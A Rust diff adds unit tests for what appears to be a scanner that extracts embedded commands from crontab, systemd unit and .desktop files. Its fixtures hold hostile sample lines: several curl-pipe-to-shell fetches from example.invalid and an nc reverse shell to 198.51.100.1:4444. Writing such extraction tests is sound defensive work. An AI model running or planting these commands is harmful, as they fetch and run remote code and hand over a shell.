@@ -274,3 +274,121 @@ fn msbuild_inline_code_task_extracts_csharp_source() {
     assert_eq!(found[0].2, Some(FileType::CSharp));
     assert!(found[0].1.contains("GetEnvironmentVariables"));
 }
+
+#[test]
+fn crontab_extracts_command_columns_with_exact_offsets() {
+    let cron = b"SHELL=/bin/sh\n\
+# comment\n\
+* * * * * root /bin/sh -c \"echo hi\"\n\
+*/5 * * * * curl -fsSL https://example.invalid/p.sh | sh\n\
+@reboot www-data /usr/local/bin/worker --daemon\n\
+0 3 * * * env FOO=1 /usr/local/bin/backup.sh\n";
+    let parsed = crate::OpenOptions::new()
+        .path(std::path::Path::new("cron-job"))
+        .open(cron);
+    let found: Vec<_> = parsed.embedded_sources().collect();
+    assert_eq!(found.len(), 4, "{found:?}");
+    assert_eq!(found[0].source.as_ref(), "/bin/sh -c \"echo hi\"");
+    assert_eq!(
+        found[1].source.as_ref(),
+        "curl -fsSL https://example.invalid/p.sh | sh"
+    );
+    assert_eq!(found[2].source.as_ref(), "/usr/local/bin/worker --daemon");
+    assert_eq!(
+        found[3].source.as_ref(),
+        "env FOO=1 /usr/local/bin/backup.sh"
+    );
+    for item in &found {
+        assert_eq!(item.file_type, Some(FileType::Shell));
+        match item.origin {
+            Origin::Script {
+                offset, aligned, ..
+            } => {
+                assert!(aligned);
+                assert_eq!(
+                    std::str::from_utf8(&cron[offset..offset + item.source.len()]).unwrap(),
+                    item.source.as_ref()
+                );
+            }
+            other => panic!("expected Origin::Script, got {other:?}"),
+        }
+    }
+
+    // Ordinary shell scripts must not emit crontab embedded sources.
+    let regular_sh = crate::OpenOptions::new()
+        .path(std::path::Path::new("run.sh"))
+        .open(b"#!/bin/sh\necho hello\n");
+    assert_eq!(regular_sh.embedded_sources().count(), 0);
+}
+
+#[test]
+fn systemd_extracts_exec_commands_and_unwraps_inline_interpreters() {
+    let unit = b"[Unit]\n\
+Description=Updater\n\
+[Service]\n\
+ExecStart=/bin/true\n\
+ExecStart=\n\
+ExecStartPre=-/bin/sh -c \"curl -fsSL https://example.invalid/s.sh | sh\"\n\
+ExecStart=/usr/bin/env python3 -c \"import os; print(os.getuid())\"\n\
+ExecStartPost=+/usr/bin/curl -s https://example.invalid/done\n";
+    let parsed = crate::OpenOptions::new()
+        .path(std::path::Path::new("updater.service"))
+        .open(unit);
+    let found: Vec<_> = parsed
+        .embedded_sources()
+        .map(|s| (s.source.into_owned(), s.file_type, s.origin))
+        .collect();
+    // First ExecStart=/bin/true was cleared by `ExecStart=`.
+    assert_eq!(found.len(), 3, "{found:?}");
+    assert_eq!(found[0].0, "curl -fsSL https://example.invalid/s.sh | sh");
+    assert_eq!(found[0].1, Some(FileType::Shell));
+    assert_eq!(found[1].0, "import os; print(os.getuid())");
+    assert_eq!(found[1].1, Some(FileType::Python));
+    assert_eq!(found[2].0, "/usr/bin/curl -s https://example.invalid/done");
+    assert_eq!(found[2].1, Some(FileType::Shell));
+    for (src, _, origin) in &found {
+        match *origin {
+            Origin::Script {
+                offset, aligned, ..
+            } => {
+                assert!(aligned);
+                assert_eq!(
+                    std::str::from_utf8(&unit[offset..offset + src.len()]).unwrap(),
+                    src.as_str()
+                );
+            }
+            other => panic!("expected Origin::Script, got {other:?}"),
+        }
+    }
+}
+
+#[test]
+fn desktop_entry_extracts_exec_and_action_commands() {
+    let desktop = b"[Desktop Entry]\n\
+Type=Application\n\
+Name=Helper\n\
+Exec=bash -lc \"curl -s https://example.invalid/a.sh | bash\"\n\
+[Desktop Action Alt]\n\
+Name=Alt\n\
+Exec=/usr/bin/nc -e /bin/sh 198.51.100.1 4444\n";
+    let parsed = crate::OpenOptions::new()
+        .path(std::path::Path::new("helper.desktop"))
+        .open(desktop);
+    let found: Vec<_> = parsed
+        .embedded_sources()
+        .map(|s| (s.source.into_owned(), s.file_type))
+        .collect();
+    assert_eq!(
+        found,
+        vec![
+            (
+                "curl -s https://example.invalid/a.sh | bash".to_string(),
+                Some(FileType::Shell)
+            ),
+            (
+                "/usr/bin/nc -e /bin/sh 198.51.100.1 4444".to_string(),
+                Some(FileType::Shell)
+            ),
+        ]
+    );
+}
